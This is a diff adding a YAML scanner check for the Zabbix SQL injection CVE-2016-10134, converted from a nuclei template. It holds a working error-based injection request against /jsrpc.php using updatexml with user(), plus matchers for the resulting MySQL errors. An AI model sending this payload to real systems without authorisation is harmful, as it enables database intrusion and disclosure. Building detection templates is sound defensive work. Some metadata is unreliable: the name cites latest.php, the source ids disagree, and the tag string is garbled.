@@ -1,0 +1,71 @@
+Id:
+VulnIde: 'vuln-Tss-18749'
+Name: 'SQL injection vulnerability in zabbix "latest.php"'
+CVEId: 'CVE-2016-10134'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/jsrpc.php?type=0&mode=1&method=screen.get&profileIdx=web.item.graph&resourcetype=17&profileIdx2=updatexml(0,concat(0xa,user()),0)::'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'nuclei 语料路径请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      Error in query [INSERT INTO profiles (profileid, userid
+      You have an error in your SQL syntax
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】SQL injection vulnerability in zabbix "latest.php"
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-31588），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-31588）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=131588
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SQL injection vulnerability in zabbix "latest.php"
+    Description: |
+      【语料描述】SQL injection vulnerability in zabbix "latest.php"
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-31588），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-31588）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL injection vulnerability in zabbix "latest.php"
+    Description: |
+      [Corpus] SQL injection vulnerability in zabbix "latest.php" (xsssql aid-31588). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: c,v,e,,,c,v,e,2.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
